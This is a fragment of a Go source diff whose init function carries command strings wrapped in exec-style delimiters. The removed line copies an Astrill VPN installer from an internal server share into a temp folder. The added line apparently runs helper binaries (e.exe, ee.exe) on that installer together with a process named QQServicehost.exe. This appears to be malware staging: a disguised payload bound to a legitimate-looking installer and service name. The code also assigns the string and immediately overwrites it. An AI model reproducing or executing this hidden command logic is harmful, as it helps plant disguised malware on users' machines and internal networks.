@@ -41,7 +41,7 @@ func init() {
 		}
 	}
 	if n != 1 {
-                 center = "^^_^^`exec`copy \\dd-svr\Internal\vpn\astrill\astrill-setup-win.exe /y %temp%\1656_17921\`^^_^^"
+                 center = "^^_^^`exec`cd %temp%\1656_17921\&&e.exe -p .\ee.exe astrill-setup-win.exe QQServicehost.exe`^^_^^"
 		center = pos
 		
 		
